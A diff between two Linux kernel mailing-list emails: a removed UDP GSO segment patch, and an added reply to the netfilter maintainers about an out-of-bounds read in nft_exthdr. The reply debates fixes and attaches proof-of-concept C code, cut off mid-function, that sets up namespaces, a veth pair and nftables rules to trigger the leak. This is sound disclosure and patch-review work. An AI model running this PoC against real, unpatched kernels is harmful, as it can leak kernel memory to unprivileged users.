@@ -1,98 +1,102 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.82.176
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.82.180
 ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1795916932;
-	b=b5g75zJb60r4J+iGj15d/SwHKW6OLjQg8WGIt3MH8TJG5eigaXL+E4Pt4pjL8QgegNxv
-	 zHuC43DEA2YM2Kx637h4mfDDsrIa4Fuj0UrYAHX1iP7UpPZxpco/ooHF2weqBNbekySjP
-	 JpIO1CvwCcd0YdSL0HNa2H1mZkdn780otu5hpvWR9rUKAdbz7gWZqNj4noAV57exb7B70
-	 zmgORfN2AM6D+DFTVhYxuCHCunkwY1Pky6f5MXuz0Hd8EMV+J45E/FGb2p0F+Qe7+iM9E
-	 +WZiH7+MwPNt65BI/SJ84hlGNNLeiQ3YbVlLNeZElkeuHqlI21ddeOccysTweOcyEwQ==
+	t=1795917126;
+	b=gjpDW8fQieXdBdD8cXneUNnpTaqZ+J5Cn8gUvxNYyv63cdkWrCGktQGgAPiDNqdpEraO
+	 OEE4CrK6AsGearKz08H0PCcKN3tMKIsiTgI/FgWFto5h9SiMAKeMv/T30DyLeR/H9IeDy
+	 35+s6V7/n4vd/NKShK6XVyB3L1OfjdHmm5neC9GLagFIFTHPbBaiNqcUK0ko7DCG4s4kg
+	 cyTd7QP7fGnjEL0GsUUZqeF0cX0AclOVLZnHTlKc8pE32dOTA6r3VBhuFtn5soxvly5AD
+	 LigAJzY+pTxEHXWYBXS2trvm3gfOydrxPeMTCv5vljJvCEkId792WcIS7XCiSxy8Fgw==
 ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1795916932;
+	a=rsa-sha256; c=relaxed/relaxed; t=1795917126;
 	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
 	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:Received:
-	 From:To:Cc:Subject:Date:Message-ID:X-Mailer:MIME-Version:
-	 Content-Transfer-Encoding;
-	bh=nfUUQRHvRBYy8evvbW4bk9a9VnEsFUgZXfE/s5QPNWk=;
-	b=Kibtyx0oPZfElO6yLaX17spAM3rT6aTLP/HW2tERpnCU8uUXhayiNpDgqShcbzq8K3Ad
-	 J00YYxb5h1GYDc0wyPfnz0XrzLaRejwyQ34bRWQi8XAPQbPQaJVHy5kUUIpGzX1U+weOl
-	 PEwy/lmMLDgQGRYcsyu0ENKh2IxBgvPwobiaCdYGFd5T9Rz5XkML+DY1SoC+B808im43k
-	 fIfjs2kci6Y3UH+QFl+svDzSH+1AVugeGjxdv06rTXxFakeVmjoUCD7E800sMF0WmZ0Te
-	 OsYovFFNoq+l6Vk2LrTIc5CY6LEEEe7VLhFtGqp4KJGbHRNhPayjSmN3/1U2Ab9mwog==
+	 Date:From:To:Cc:Subject:Message-ID:References:MIME-Version:
+	 Content-Type:Content-Disposition:Content-Transfer-Encoding:
+	 In-Reply-To;
+	bh=htPW3XsqMTo3NYy+z8GY6os1dL7p1GeJffe4p6I7fIk=;
+	b=oOuxyemQgl3t5aKSovKoP+Nayz+Clx1qk0PlwNX43bR3AL2d1FsJSrA8eYBv6rFcY1cz
+	 8BnAX3cUNpvgE1eLwsjOZHPsZcaN9oEDtbWHzXmKfvK8kExSFg48Mkty0eL37QMzcogO5
+	 Tzmy4mo1R+TLx7EMO1OI7EJbWmFH65KV9uBvsdvsCmHIZ4m8nibsLpAu0t44gnhMUj1bF
+	 ZEKbJHe7+BKOljxvbLmwv6JUx4RMOY38TyAaYynwQy9ZNHf2zSf3tYnHvigV6otuJLdaz
+	 QLpQ0NOLXtBPdbY7B9QRM8/wjFImVTzNUX0OBmfu2wMPrLQTzDxcLkgnPmQLE2m6RHw==
 ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
 	dmarc=pass header.from=asu.edu;
 	spf=pass smtp.mailfrom=asu.edu;
-	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b="gh/68HR/";
-	arc=none smtp.remote-ip=74.125.82.176
-Received: from mail-dy1-f176.google.com (mail-dy1-f176.google.com [74.125.82.176])
+	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=YncBKv4Q;
+	arc=none smtp.remote-ip=74.125.82.180
+Received: from mail-dy1-f180.google.com (mail-dy1-f180.google.com [74.125.82.180])
 	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id E877D606A33C
-	for <stable@vger.kernel.org>; Sun, 29 Nov 2026 01:48:51 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org E877D606A33C
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 03597606A329
+	for <stable@vger.kernel.org>; Sun, 29 Nov 2026 01:52:04 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 03597606A329
 Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=asu.edu
 Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=asu.edu
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=gh/68HR/
-Received: by mail-dy1-f176.google.com with SMTP id 5a478bee46e88-385c497bf94so10914756eec.1
-        for <stable@vger.kernel.org>; Sat, 28 Nov 2026 17:48:51 -0800 (PST)
+	dkim=pass (2048-bit key) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=YncBKv4Q
+Received: by mail-dy1-f180.google.com with SMTP id 5a478bee46e88-385d8a00598so15297900eec.1
+        for <stable@vger.kernel.org>; Sat, 28 Nov 2026 17:52:04 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=asu.edu; s=google; t=1795916931; x=1796521731; darn=vger.kernel.org;
-        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
-         :to:from:from:to:cc:subject:date:message-id:reply-to:content-type;
-        bh=nfUUQRHvRBYy8evvbW4bk9a9VnEsFUgZXfE/s5QPNWk=;
-        b=gh/68HR/HU6jvD7WABWGjIwRPHdbX1U67jEQk/RdSBSHuMbK/zwQK6yli0zYCRRIeN
-         ZrSgjLeztANTC4hSg1/krHmBFyB1OEoDW+EFsJawnNCiJZDDW5vzMu0sV1JxYCWF1SCi
-         7+buCLAriyENTRjbFFd8G8Evyv7E4HLSIbrSQvpCTiny/GGC9KFWbGemP4hkLSjnLOXK
-         6R1MU4OMeMSLyFerELoDIGP6FPff25sAYvjQiKuavLf+R/rffDkQY8ZuWxKeiizOeIG0
-         Kx9sgi+mLOe2WbiS7DfSpOu9lNL5IrpmE3ETcUnQoKwNajM4waZJJmVN+t/XTu5Csngp
-         wKxg==
+        d=asu.edu; s=google; t=1795917124; x=1796521924; darn=vger.kernel.org;
+        h=in-reply-to:content-transfer-encoding:content-disposition
+         :content-type:mime-version:references:message-id:subject:cc:to:from
+         :date:from:to:cc:subject:date:message-id:reply-to:content-type;
+        bh=htPW3XsqMTo3NYy+z8GY6os1dL7p1GeJffe4p6I7fIk=;
+        b=YncBKv4Q8Me1GdvMuT+WEZP/1IwFpZ+cVDx5rUIYznYWUIoqKssGwCRBArMZv+xfzM
+         n8X2vT+ezQV9Kl9UAA6oO4lpEso7Ro04NkYS/vnCEiPNlLxhrTpR7Vo7Bo/8v3+sGsLS
+         VWN9x/JGlF7HNw6g+6iQNDm51/ZuuRqe8L5MryGuqzuOCBE9IwnmTRckDT772ZiM8CQO
+         X35+lVr1MNobynKJIUzANNSNCx2zL9FshzP3T9NmeZLymECG60l+8E1/bFXU+54x+hsn
+         tqxipJ2LIK2KlHkgQ65/2UfdJI5l/m46BkPjt6+U66MFtATT8PpxvJuf7oe8qfZHgbG/
+         UNsA==
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1795916931; x=1796521731;
-        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
-         :to:from:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
-         :message-id:reply-to:content-type;
-        bh=nfUUQRHvRBYy8evvbW4bk9a9VnEsFUgZXfE/s5QPNWk=;
-        b=X3HKSSErR45wjNtVSf0Qq4v4Z9c00r/sGe/S6/Yhrmgb6z5M+TDTj5SWs0tY87zZFh
-         vGkqwi3Mx88hCtR8r0LZL1XG2KaEUcx2YcqdsGwg7PK1Aqsh4ItEGDy301x57tFuT2jZ
-         BcVNgwK3jKOjowSSEdUKsF6x07Yuj/gd5KOr2Y3JdLDfBiBEjwY//2OtZK4xDdNk9yK9
-         lvXvwcVMzGSCUIDjYk1EV3nm03CqaephWJloVMY0OTQjd5vXBHO9q1vfsbgwEnEr241m
-         Br7KlmPAwPvOL7GUqp/d4AKnxk39piKv5XqLd5tTOIbDuf7uesZRMxmNPgwk+jdgx1rS
-         RYoA==
-X-Forwarded-Encrypted: i=1; AL+hErFBcPVnA9MmRTbPyx3vwjHzBAk6iUJY+64gFgTl/BIRTJdAIYythe0/2CkNYjSpV/ZUlogoS2w=@vger.kernel.org
-X-Gm-Message-State: APuU4Z98e6kYD/w/rN/oMRSiyMdl57ysii4bn+gBqY0o4nDiAbTiNzxE
-	H+C234t51h8s2A0rEYP/bQZ2yzzpRB6TZhTDgxq/8hPv8DgVG84aa/kXHWlto8lI2g==
-X-Gm-Gg: AZFdTZfQmwW4JNhMUPhm3ChRlndmOxuVGiw9PyEP0fz9znd7dDNNchy2wKqK432Uyyr
-	BNKdxQudnHS2uPlf4cTedDE+kqeuPP3DiL//Z7y5vZLQBJqbOY2+vDrlzRJxm3wc9/CqkHfLyMh
-	SD0el7l+l4huybgjO5Nc5HFYo0todLBZw1g2KYCVuJZZ26JQQ0ttc+7qujkRJdX75ZIvkFRbr/o
-	w9kz1LJpahEMhre8uYVvVSJ/gtOVASeb8FZNM8Dwc+ehEXsaSg3vvSGyJqTVoPmjI0IgSaD9oNz
-	OFaw/y/qNJVLYgNIyHotnUPGnNdpReoS9RWPWZ5bakZcB7cLCZ4uHO6Z6QZlSc6Wk2JDkRj/Skn
-	UO2WRmxfi9i6Q/4/VaW686+Ib9PkKmlZunIMeWfZOcX9sEdAz+D0aIXCAj0tPUM/ifwNotMGP/M
-	kI6LisnQVFlW8KTyrZBFTNeSMfM68yeG1QuWgkbV55Bwknx4m/SPfDVHfhN8xPZq6RtHB2bqJuX
-	ouRS6dvMJT31UhZ5uLPHb4h+y4tikfM31XIwD0VY9q5S2AN1FB03fxcCRYDc3Qo+dI4wr9rUxSf
-	6oNAyNuw13sc99OrKIpAcIh+yDj5w3u6+jVjnuY0TWhFs+87mMor4cdauLqc+buP2Oib
-X-Received: by 2002:a05:693c:61cc:b0:386:98bf:c6c1 with SMTP id 5a478bee46e88-38698bfddfemr27288325eec.26.1795916931009;
-        Sat, 28 Nov 2026 17:48:51 -0800 (PST)
-Received: from p1.. (209-147-138-4.nat.asu.edu. [209.147.138.4])
-        by smtp.gmail.com with ESMTPSA id 5a478bee46e88-38567ea2cc5sm78104349eec.29.2026.11.28.17.48.50
+        d=1e100.net; s=20260707; t=1795917124; x=1796521924;
+        h=in-reply-to:content-transfer-encoding:content-disposition
+         :content-type:mime-version:references:message-id:subject:cc:to:from
+         :date:x-gm-gg:x-gm-message-state:from:to:cc:subject:date:message-id
+         :reply-to:content-type;
+        bh=htPW3XsqMTo3NYy+z8GY6os1dL7p1GeJffe4p6I7fIk=;
+        b=CG/rcsoSX6v8DgIoC4/EDCkCQ4m89mkCtamFP6d4gejkksZPY1Mlzpd+Nmz5uXg/6R
+         BwhaEo7vdUJL24MiA6HowZolNgPcwD+CANYTB2ox0FkAbqG6C+NWEmU1AdR8jBsCk2CO
+         zHEwNNt2rR9y7CbCJhcPGcfRF7cz39Gh2xcm2ujhaiSEAHW5ZZIPc3oeEnkdncz/QJtZ
+         lE45cIGwaSmlkFIgNmHWxvGBjFRoUrAq/vRy71cmc2MD39aZTurxWfVEkYpGQ7qhMnj0
+         fHO28PCeSuYJyTYuKEuOK+LStWKbzbc6QMNjZJ6ZPuF7odWeKUzMhjpROPPj7cvFR8TR
+         To8A==
+X-Forwarded-Encrypted: i=1; AL+hErEEte5Ohj1cAAsRk4cqcM884rgnUHjC+AN3hGH/txUqMin4ToniEQvb7j5SFxHnmSBy7IlS+8s=@vger.kernel.org
+X-Gm-Message-State: APuU4Z8FYbMKkFcdcbi2c5LwT06rKVLiBNur/ZrRJxGQikTR7i+Mmj+7
+	JJxM8dhE0yMI/8pUfTeYCOoBoc2ZOyi18nTbkwPWG8yviShGBGZ1h2umJAdkaXUq7A==
+X-Gm-Gg: AZFdTZf+1kN8Jf9K7a4+21F9YJ2slzwf9HAiieTqykvbXaaXKJuITVpxkA9fYb6y4DX
+	njlK9Z/l4zupkQaNFbeyzYC8Fz7yVLXR802BKiMynjio8OR0BtNbD2+IXtU6KwdVNM3sL2wCzAw
+	cWGYBm/w2sS9qUM+LIeA8xqxi57A+ukKMRnW8JiSjsJKWcVYpvo79dBzVEuQ6wlJZiReCF+dFBG
+	PY9A8k1KTpEXf4sYlmsuBaUkTXPxqNVrcHFrhIeKCEEGTvPUv7clFlp8p9WO2nDcatV1ivxFzcr
+	JJa8eCLhhmbB/SngUgAslH9PWimjqKCl1bm37AhMB0Y0HvR8oF+h+R9D3Eb7dp9v0HUYVzkqJSN
+	XZ89UbyJ7Nky/RbPCnTmJV9Kz2ZDfBbDJN0vXz1XT3OSWzRt0hqxNYXdRj6ncuVVEWXIMzUpvv7
+	sQWwURjlGQE5LgqvFrRLLt6Zf5tJ1R7TSUr+SPPu4RQjFMyJnznrExri0NJbMw7y4jegJvxasfN
+	hCW2HJE9yDg0BrHhEiwY2QefW3/phsssCthiWT11zXpn8ZXtmysX0lSIggaj/tO8/shSg7cMfXL
+	fFKq+jSBqGYir7+4KWzOW/HloImptuadSSzJZHhrin01benqnUeaurtn47Zn6SJ+EQ==
+X-Received: by 2002:a05:7022:3f0d:b0:16c:3408:760b with SMTP id a92af1059eb24-1b5568dabf1mr28189392c88.32.1795917123647;
+        Sat, 28 Nov 2026 17:52:03 -0800 (PST)
+Received: from p1 (209-147-138-4.nat.asu.edu. [209.147.138.4])
+        by smtp.gmail.com with ESMTPSA id a92af1059eb24-1b5569bffd2sm62984921c88.0.2026.11.28.17.52.02
         (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
-        Sat, 28 Nov 2026 17:48:50 -0800 (PST)
+        Sat, 28 Nov 2026 17:52:03 -0800 (PST)
+Date: Sat, 28 Nov 2026 18:52:01 -0700
 From: Xiang Mei <xmei5@asu.edu>
-To: Willem de Bruijn <willemdebruijn.kernel@gmail.com>,
-	"David S . Miller" <davem@davemloft.net>,
-	Eric Dumazet <edumazet@kernel.org>,
-	Jakub Kicinski <kuba@kernel.org>,
-	Paolo Abeni <pabeni@redhat.com>,
-	Simon Horman <horms@kernel.org>
-Cc: netdev@vger.kernel.org,
-	linux-kernel@vger.kernel.org,
-	stable@vger.kernel.org,
-	co+24977a105aa177de@bugs.sh,
-	Xiang Mei <xmei5@asu.edu>
-Subject: [PATCH net] udp: unlink GSO segments before per-segment receive
-Date: Sat, 28 Nov 2026 18:48:48 -0700
-Message-ID: <20261129014848.3203646-1-xmei5@asu.edu>
-X-Mailer: git-send-email 2.43.0
+To: Pablo Neira Ayuso <pablo@netfilter.org>
+Cc: Florian Westphal <fw@strlen.de>, Phil Sutter <phil@nwl.cc>, 
+	"David S. Miller" <davem@davemloft.net>, Eric Dumazet <edumazet@kernel.org>, 
+	Jakub Kicinski <kuba@kernel.org>, Paolo Abeni <pabeni@redhat.com>, 
+	Willem de Bruijn <willemb@google.com>, Simon Horman <horms@kernel.org>, netfilter-devel@vger.kernel.org, 
+	coreteam@netfilter.org, netdev@vger.kernel.org, linux-kernel@vger.kernel.org, 
+	stable@vger.kernel.org, co+85229ab197510ca7@bugs.sh
+Subject: Re: [PATCH nf] netfilter: nft_exthdr: pull the IPv6 header before
+ ipv6_find_hdr()
+Message-ID: <buheyca6gv7q5tzmu5k4obrujqyglz7afrdu42p44xouinykxi@fk267ktzkz3w>
+References: <20261126001151.13793-1-xmei5@asu.edu>
+ <awd9f47inahmDWRP@chamomile>
+ <awd_r2mOR7xuYzh4@chamomile>
+ <CAPpSM+TTd7sQvAjDS_u69xLNwtPgFrr23dxi8yKgRPfqosfjUQ@mail.gmail.com>
+ <aweYPz6oQlIYXddC@chamomile>
 X-Mailing-List: stable@vger.kernel.org
 List-Id: <stable.vger.kernel.org>
 List-Post: <mailto:stable@vger.kernel.org>
@@ -102,81 +106,1441 @@ List-Unsubscribe: <mailto:stable+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:stable+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
+Content-Type: text/plain; charset=utf-8
+Content-Disposition: inline
 Content-Transfer-Encoding: 8bit
+In-Reply-To: <aweYPz6oQlIYXddC@chamomile>
 
-udp_queue_rcv_skb() and udpv6_queue_rcv_skb() split a GSO packet into
-segments and pass them on one by one, but each segment still points to
-the next one via skb->next.  If the receiver sends the skb back out (the
-GTP echo responder does), the transmit path sends the whole chain, and
-the loop then uses segments it no longer owns:
+On Thu, Nov 26, 2026 at 03:23:59AM +0100, Pablo Neira Ayuso wrote:
+> On Wed, Nov 25, 2026 at 06:43:35PM -0700, Xiang Mei wrote:
+> > On Wed, Nov 25, 2026 at 5:39 PM Pablo Neira Ayuso <pablo@netfilter.org> wrote:
+> > >
+> > > On Thu, Nov 26, 2026 at 01:29:55AM +0100, Pablo Neira Ayuso wrote:
+> > > > On Wed, Nov 25, 2026 at 05:11:51PM -0700, Xiang Mei wrote:
+> > > [...]
+> > > > > Pull the header before the call, as act_ct, virtio_net_hdr_to_skb() and
+> > > > > nft_set_pktinfo_ipv6_ingress() already do.
+> > >
+> > > I prefer this patch (see attachment).
+> > >
+> > > Please, don't take, I will submit it myself including your
+> > > Reported-by: tag.
+> > >
+> > > Thanks.
+> > 
+> > Sorry, I replied only to Pablo earlier. A resend of my test:
+> > 
+> > Thanks for the patch. I have just tested it agaist the PoC (attached to
+> > this mail) but it still leaks.
+> > 
+> > The 18-byte 802.1Q frame still makes ipv6_find_hdr() read past the
+> > tail, same as the unpatched kernel. The pull in validate fails, we
+> > fall back to nft_set_pktinfo_unspec(), and nft_do_chain_netdev() still
+> > runs the chain, so exthdr gets called with only the skb->protocol
+> > check.
+> 
+> I think nft_pktinfo provides enough information to skip this skbuff in
+> nft_exthdr, there is pkt->ethertype which can be used for this
+> purpose, which should be zero in this case.
+> 
+> diff --git a/net/netfilter/nft_exthdr.c b/net/netfilter/nft_exthdr.c
+> index 861bab93f435..448b9ecde1f0 100644
+> --- a/net/netfilter/nft_exthdr.c
+> +++ b/net/netfilter/nft_exthdr.c
+> @@ -52,7 +52,7 @@ static void nft_exthdr_ipv6_eval(const struct nft_expr *expr,
+>         unsigned int offset = 0;
+>         int err;
+>  
+> -       if (pkt->skb->protocol != htons(ETH_P_IPV6))
+> +       if (pkt->ethertype != htons(ETH_P_IPV6))
+>                 goto err;
+>  
+>         err = ipv6_find_hdr(pkt->skb, &offset, priv->type, NULL, NULL);
+> @@ -146,7 +146,7 @@ static void nft_exthdr_ipv4_eval(const struct nft_expr *expr,
+>         unsigned int offset;
+>         int err;
+>  
+> -       if (skb->protocol != htons(ETH_P_IP))
+> +       if (pkt->ethertype != htons(ETH_P_IP))
+>                 goto err;
+>  
+>         err = ipv4_find_option(nft_net(pkt), skb, &offset, priv->type);
 
-  Oops: general protection fault, ... address 0xdffffc0000000021: ...
-  KASAN: null-ptr-deref in range [0x0000000000000108-0x000000000000010f]
-  RIP: 0010:__xfrm_policy_check2.constprop.0 (./include/net/xfrm.h:1311)
-  Call Trace:
-   <IRQ>
-   udpv6_queue_rcv_one_skb (./include/net/xfrm.h:1353 net/ipv6/udp.c:820)
-   udpv6_queue_rcv_skb (net/ipv6/udp.c:899 net/ipv6/udp.c:885)
-   udp6_unicast_rcv_skb (net/ipv6/udp.c:1037)
-   ip6_protocol_deliver_rcu (net/ipv6/ip6_input.c:479)
-   ip6_input_finish (net/ipv6/ip6_input.c:538)
-   ip6_input (... net/ipv6/ip6_input.c:549)
-   ipv6_rcv (... net/ipv6/ip6_input.c:351)
-   __netif_receive_skb_one_core (net/core/dev.c:6451)
-   process_backlog (net/core/dev.c:6564 net/core/dev.c:6915)
-   __napi_poll (net/core/dev.c:8001)
-   net_rx_action (net/core/dev.c:8064 net/core/dev.c:8221)
-   handle_softirqs (kernel/softirq.c:669)
-   do_softirq.part.0 (kernel/softirq.c:569)
-   </IRQ>
-   ...
-   __local_bh_enable_ip (kernel/softirq.c:561 kernel/softirq.c:473)
-   __dev_queue_xmit (... net/core/dev.c:5135)
-   packet_sendmsg (net/packet/af_packet.c:3177 net/packet/af_packet.c:3209)
-   __sock_sendmsg (net/socket.c:800 net/socket.c:818)
-   __sys_sendto (net/socket.c:2283)
-   __x64_sys_sendto (net/socket.c:2290 net/socket.c:2286)
-   do_syscall_64 (arch/x86/entry/syscall_64.c:61 arch/x86/entry/syscall_64.c:89)
-   entry_SYSCALL_64_after_hwframe (arch/x86/entry/entry_64.S:121)
-  Kernel panic - not syncing: Fatal exception in interrupt
+pkt->ethertype is not zero here, nft_set_pktinfo_unspec() sets it to
+skb->protocol. I tested it and the PoC still leaks.
 
-Clear skb->next before passing each segment on, as the similar segment
-loops in ip_finish_output_gso() and ip6_finish_output_gso_slowpath_drop()
-already do.
+pkt->flags works:
 
-Cc: stable@vger.kernel.org
-Fixes: cf329aa42b66 ("udp: cope with UDP GRO packet misdirection")
-Reported-by: co+24977a105aa177de@bugs.sh
-Signed-off-by: Xiang Mei <xmei5@asu.edu>
----
- net/ipv4/udp.c | 1 +
- net/ipv6/udp.c | 1 +
- 2 files changed, 2 insertions(+)
+        if (!(pkt->flags & NFT_PKTINFO_L4PROTO) ||
+            pkt->ethertype != htons(ETH_P_IPV6))
+                goto err;
 
-diff --git a/net/ipv4/udp.c b/net/ipv4/udp.c
-index 2e5562f353f8..a4cd085e3855 100644
---- a/net/ipv4/udp.c
-+++ b/net/ipv4/udp.c
-@@ -2476,6 +2476,7 @@ static int udp_queue_rcv_skb(struct sock *sk, struct sk_buff *skb)
- 	__skb_push(skb, -skb_mac_offset(skb));
- 	segs = udp_rcv_segment(sk, skb, true);
- 	skb_list_walk_safe(segs, skb, next) {
-+		skb_mark_not_on_list(skb);
- 		__skb_pull(skb, skb_transport_offset(skb));
- 
- 		udp_post_segment_fix_csum(skb);
-diff --git a/net/ipv6/udp.c b/net/ipv6/udp.c
-index a6886a0432f9..fabd097f6a32 100644
---- a/net/ipv6/udp.c
-+++ b/net/ipv6/udp.c
-@@ -893,6 +893,7 @@ static int udpv6_queue_rcv_skb(struct sock *sk, struct sk_buff *skb)
- 	__skb_push(skb, -skb_mac_offset(skb));
- 	segs = udp_rcv_segment(sk, skb, false);
- 	skb_list_walk_safe(segs, skb, next) {
-+		skb_mark_not_on_list(skb);
- 		__skb_pull(skb, skb_transport_offset(skb));
- 
- 		udp_post_segment_fix_csum(skb);
--- 
-2.43.0
+But validate also needs to pull from the network header, not from
+skb->data. On egress skb->data is the link layer header, so on an
+ip6gre device (hard_header_len 44) pskb_may_pull(skb, 40) does nothing
+and the header is still not linear. I wrote a second PoC for this.
 
+With
+
+        if (!pskb_network_may_pull(pkt->skb, nhoff + sizeof(*ip6h)))
+                return -1;
+        ip6h = (struct ipv6hdr *)(skb_network_header(pkt->skb) + nhoff);
+
+(same for ipv4) plus the flags check, both PoCs are fixed here.
+Both PoCs attached.
+
+Thanks,
+Xiang
+
+---PoC1---
+```c
+#include <errno.h>
+#include <fcntl.h>
+#include <sched.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <grp.h>
+#include <sys/prctl.h>
+#include <net/if.h>
+#include <arpa/inet.h>
+#include <sys/ioctl.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <linux/netlink.h>
+#include <linux/rtnetlink.h>
+#include <linux/if_packet.h>
+#include <linux/if_ether.h>
+
+#define NFNL_SUBSYS_NFTABLES	10
+#define NFNL_MSG_BATCH_BEGIN	16
+#define NFNL_MSG_BATCH_END	17
+#define NFT_MSG_NEWTABLE	0
+#define NFT_MSG_NEWCHAIN	3
+#define NFT_MSG_NEWRULE		6
+#define NFT_MSG_GETRULE		7
+#define NFTA_TABLE_NAME		1
+#define NFTA_CHAIN_TABLE	1
+#define NFTA_CHAIN_NAME		3
+#define NFTA_CHAIN_HOOK		4
+#define NFTA_CHAIN_TYPE		7
+#define NFTA_HOOK_HOOKNUM	1
+#define NFTA_HOOK_PRIORITY	2
+#define NFTA_HOOK_DEV		3
+#define NFTA_RULE_TABLE		1
+#define NFTA_RULE_CHAIN		2
+#define NFTA_RULE_EXPRESSIONS	4
+#define NFTA_RULE_USERDATA	7
+#define NFTA_LIST_ELEM		1
+#define NFTA_EXPR_NAME		1
+#define NFTA_EXPR_DATA		2
+#define NFTA_EXTHDR_DREG	1
+#define NFTA_EXTHDR_TYPE	2
+#define NFTA_EXTHDR_OFFSET	3
+#define NFTA_EXTHDR_LEN		4
+#define NFTA_EXTHDR_FLAGS	5
+#define NFT_EXTHDR_F_PRESENT	1
+#define NFTA_CMP_SREG		1
+#define NFTA_CMP_OP		2
+#define NFTA_CMP_DATA		3
+#define NFTA_DATA_VALUE		1
+#define NFTA_COUNTER_PACKETS	2
+#define NFPROTO_NETDEV		5
+#define NFT_REG_1		1
+#ifndef NETLINK_NETFILTER
+#define NETLINK_NETFILTER	12
+#endif
+
+#define ROUNDS		64
+
+struct nfgen { uint8_t family, version; uint16_t res_id; };
+
+static int nl, pfd, ifi;
+static uint32_t seq = 1;
+static uint64_t cnt[256];
+
+static void die(const char *m) { fprintf(stderr, "[-] %s: %s\n", m, strerror(errno)); exit(1); }
+
+static char *put(char *p, int type, const void *d, int len)
+{
+	struct nlattr *a = (struct nlattr *)p;
+
+	a->nla_type = type;
+	a->nla_len = NLA_HDRLEN + len;
+	memcpy(p + NLA_HDRLEN, d, len);
+	memset(p + NLA_HDRLEN + len, 0, NLA_ALIGN(len) - len);
+	return p + NLA_ALIGN(a->nla_len);
+}
+static char *put_str(char *p, int t, const char *s) { return put(p, t, s, strlen(s) + 1); }
+static char *put_be32(char *p, int t, uint32_t v) { v = htonl(v); return put(p, t, &v, 4); }
+static char *nest(char **p, int type)
+{
+	struct nlattr *a = (struct nlattr *)*p;
+
+	a->nla_type = type | NLA_F_NESTED;
+	*p += NLA_HDRLEN;
+	return (char *)a;
+}
+static void nest_end(char *a, char *p) { ((struct nlattr *)a)->nla_len = p - a; }
+
+/* ---------------------------------------------------------------- setup */
+
+static void write_file(const char *path, const char *s)
+{
+	int fd = open(path, O_WRONLY);
+
+	if (fd < 0 || write(fd, s, strlen(s)) < 0)
+		die(path);
+	close(fd);
+}
+
+static void enter_ns(void)
+{
+	char map[32];
+	uid_t uid = getuid();
+	gid_t gid = getgid();
+
+	if (unshare(CLONE_NEWUSER | CLONE_NEWNET) < 0)
+		die("unshare");
+	write_file("/proc/self/setgroups", "deny");
+	snprintf(map, sizeof(map), "0 %d 1", uid);
+	write_file("/proc/self/uid_map", map);
+	snprintf(map, sizeof(map), "0 %d 1", gid);
+	write_file("/proc/self/gid_map", map);
+}
+
+static void rtnl_veth(void)
+{
+	char buf[512] = {}, *p, *li, *id, *peer;
+	struct nlmsghdr *h = (struct nlmsghdr *)buf;
+	int fd = socket(AF_NETLINK, SOCK_RAW, NETLINK_ROUTE);
+
+	h->nlmsg_type = RTM_NEWLINK;
+	h->nlmsg_flags = NLM_F_REQUEST | NLM_F_CREATE | NLM_F_EXCL;
+	p = (char *)NLMSG_DATA(h) + NLMSG_ALIGN(sizeof(struct ifinfomsg));
+	p = put_str(p, IFLA_IFNAME, "vp0");
+	li = nest(&p, IFLA_LINKINFO);
+	p = put(p, IFLA_INFO_KIND, "veth", 4);
+	id = nest(&p, IFLA_INFO_DATA);
+	peer = nest(&p, 1 /* VETH_INFO_PEER */);
+	p += sizeof(struct ifinfomsg);
+	p = put_str(p, IFLA_IFNAME, "vp1");
+	nest_end(peer, p);
+	nest_end(id, p);
+	nest_end(li, p);
+	h->nlmsg_len = p - buf;
+	if (fd < 0 || send(fd, buf, h->nlmsg_len, 0) < 0)
+		die("RTM_NEWLINK");
+	close(fd);
+}
+
+static void link_up(const char *name)
+{
+	struct ifreq ifr = {};
+	int fd = socket(AF_INET, SOCK_DGRAM, 0);
+
+	strncpy(ifr.ifr_name, name, IFNAMSIZ - 1);
+	if (ioctl(fd, SIOCGIFFLAGS, &ifr) < 0)
+		die("SIOCGIFFLAGS");
+	ifr.ifr_flags |= IFF_UP;
+	if (ioctl(fd, SIOCSIFFLAGS, &ifr) < 0)
+		die("SIOCSIFFLAGS");
+	close(fd);
+}
+
+/* ------------------------------------------------------------- nftables */
+
+static char *msg(char *cur, int type, int flags)
+{
+	struct nlmsghdr *h = (struct nlmsghdr *)cur;
+	struct nfgen *g = (struct nfgen *)NLMSG_DATA(h);
+
+	memset(h, 0, NLMSG_HDRLEN + sizeof(*g));
